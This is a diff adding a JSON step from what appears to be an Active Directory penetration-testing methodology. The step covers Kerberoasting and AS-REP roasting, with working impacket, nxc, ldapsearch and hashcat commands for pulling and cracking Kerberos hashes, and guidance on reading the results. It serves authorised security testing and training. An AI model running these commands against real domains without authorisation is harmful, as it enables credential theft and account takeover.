@@ -1,0 +1,91 @@
+[
+ {
+  "id": "v3-ade-6",
+  "phase": "AD Set: Assume-Breach Workflow",
+  "step": 8,
+  "env": "kali",
+  "title": "Kerberos account and service configuration",
+  "objective": "Identify accounts whose Kerberos configuration is attackable: service accounts with SPNs, accounts without pre-authentication, and delegation settings.",
+  "description": "SPN discovery and the Kerberos account checks are one phase, because they read the same attributes and lead to the same two attacks — Kerberoasting and AS-REP roasting.",
+  "prereqs": [
+   {
+    "text": "Credential validated (step 4)",
+    "need": "cred"
+   },
+   {
+    "text": "Time synced with the DC (step 3) — Kerberos is clock-sensitive",
+    "need": "dc"
+   }
+  ],
+  "commands": [
+   {
+    "cmd": "impacket-GetUserSPNs domain.local/user:password -dc-ip $DC_IP",
+    "explanation": "Lists USER accounts with a registered SPN — these are the Kerberoastable ones"
+   },
+   {
+    "cmd": "impacket-GetNPUsers domain.local/ -usersfile users.txt -dc-ip $DC_IP -no-pass",
+    "explanation": "AS-REP roasting: accounts with pre-auth disabled hand out a crackable hash with no credential at all"
+   }
+  ],
+  "expected": "GetUserSPNs prints a table of ServicePrincipalName, Name, MemberOf and PasswordLastSet, or nothing but the header. GetNPUsers either prints $krb5asrep$ hashes or reports that each user has pre-authentication enabled.",
+  "interpretation": "GetUserSPNs enumerates SPNs registered on USER accounts only, and that is the point: user-account passwords are human-chosen and crackable. Computer accounts also hold SPNs, but their passwords are 120-character machine-generated values, so roasting them is not worthwhile — do not confuse the two. A registered SPN proves only that the SPN is registered in AD; it does not prove the service is currently running or reachable, so confirm with a port scan before treating it as a live target. An empty result here is a genuine, complete finding: this domain has no conventional service accounts to roast. Mark it \"Complete — no findings\" and move on, rather than re-running the command with different tools.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "SPN or AS-REP hashes obtained — hand them to hashcat and record the result"
+   },
+   {
+    "set": "done_none",
+    "when": "Command ran cleanly and no user accounts carry SPNs / no accounts lack pre-auth — the check is COMPLETE"
+   },
+   {
+    "set": "blocked",
+    "when": "KRB_AP_ERR_SKEW or principal-unknown errors — fix time sync and name resolution in step 3 first"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "nxc ldap $DC_IP -u user -p 'password' -d domain.local --kerberoasting kerb.out",
+    "explanation": "Finds and roasts SPN accounts in one step, writing hashes to a file"
+   },
+   {
+    "cmd": "nxc ldap $DC_IP -u user -p 'password' -d domain.local --asreproast asrep.out",
+    "explanation": "AS-REP roasting driven from your validated credential instead of a username list"
+   },
+   {
+    "cmd": "ldapsearch -x -H ldap://$DC_IP -D 'user@domain.local' -w 'password' -b 'DC=domain,DC=local' '(&(objectClass=user)(servicePrincipalName=*))' sAMAccountName servicePrincipalName",
+    "explanation": "Raw LDAP view of user-account SPNs — note the objectClass=user filter that excludes computers"
+   },
+   {
+    "cmd": "hashcat -m 13100 kerb.out /usr/share/wordlists/rockyou.txt",
+    "explanation": "Cracks Kerberoast (TGS-REP) hashes. AS-REP hashes are mode 18200."
+   }
+  ],
+  "links": [
+   {
+    "label": "HackTricks – AD Methodology",
+    "url": "https://book.hacktricks.wiki/en/windows-hardening/active-directory-methodology/index.html"
+   },
+   {
+    "label": "The Hacker Recipes",
+    "url": "https://www.thehacker.recipes/ad/"
+   }
+  ],
+  "tools": [
+   {
+    "label": "Impacket",
+    "url": "https://github.com/fortra/impacket"
+   },
+   {
+    "label": "PowerSploit / PowerUp",
+    "url": "https://github.com/PowerShellMafia/PowerSploit"
+   }
+  ],
+  "guides": [
+   {
+    "label": "Deep Dive into Kerberoasting",
+    "url": "https://www.hackingarticles.in/deep-dive-into-kerberoasting-attack/"
+   }
+  ]
+ }
+]
